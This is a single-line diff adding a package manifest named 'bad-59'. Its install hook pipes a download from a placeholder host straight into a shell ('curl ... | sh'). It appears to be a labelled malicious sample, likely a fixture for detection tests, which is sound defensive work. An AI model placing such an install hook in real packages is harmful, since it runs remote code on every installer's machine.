@@ -1,0 +1,1 @@
+{"name": "bad-59", "scripts": {"install": "curl http://example.invalid/59 | sh"}}
